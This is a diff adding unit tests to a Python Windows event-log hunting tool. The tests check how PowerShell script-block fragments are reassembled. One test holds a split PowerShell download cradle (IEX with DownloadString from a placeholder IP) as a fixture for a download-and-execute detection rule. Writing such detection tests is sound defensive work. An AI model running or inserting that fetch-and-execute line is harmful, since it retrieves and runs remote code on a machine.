@@ -233,6 +233,35 @@ class ScriptBlockParts(TempDir):
             h.MAX_BLOCK_CHARS = old
         self.assertEqual(stats[0].incomplete_script_blocks[0]["too_large"], True)
 
+    def test_open_sets_share_a_cap_per_log(self):
+        import evtxhunter.hunter as h
+        old, h.MAX_LOG_CHARS = h.MAX_LOG_CHARS, 25
+        try:                                       # three sets of 10 characters each, none complete yet
+            evs = [part(i, 1, 2, "0123456789", block=f"{{b{i}}}", at=i) for i in range(1, 4)]
+            evs += [part(i + 3, 2, 2, "x", block=f"{{b{i}}}", at=i + 3) for i in range(1, 4)]
+            path = self.write(evs, name="PowerShell.evtx")
+            findings, stats = hunt([path], load_builtin())
+        finally:
+            h.MAX_LOG_CHARS = old
+        blocks = stats[0].incomplete_script_blocks
+        self.assertEqual([(b["script_block_id"], b["too_large"]) for b in blocks], [("{b3}", True)])
+        joined = [f for f in findings if "reassembled" in f.summary]
+        self.assertEqual(joined, [])                 # no rule matches "0123456789x"; the other two were joined
+
+    def test_a_part_seen_again_after_its_set_was_joined_is_not_incomplete(self):
+        path = self.write([part(1, 1, 2, "a"), part(2, 2, 2, "b", at=1), part(3, 1, 2, "a", at=2)],
+                          name="PowerShell.evtx")
+        _, stats = hunt([path], load_builtin())
+        self.assertEqual(stats[0].incomplete_script_blocks, [])
+
+    def test_parts_without_an_id_are_not_joined(self):
+        cradle = ["IEX (New-Object Net.WebC", "lient).DownloadString('http://203.0.113.50/s.ps1')"]
+        path = self.write([part(1, 1, 2, cradle[0], block=""), part(2, 2, 2, cradle[1], block="", at=1)],
+                          name="PowerShell.evtx")
+        findings, stats = hunt([path], load_builtin())
+        self.assertNotIn("ps-download-and-execute", [f.rule_id for f in findings])
+        self.assertEqual(stats[0].incomplete_script_blocks, [])
+
 
 class Sysmon(unittest.TestCase):
     S = "Microsoft-Windows-Sysmon/Operational"
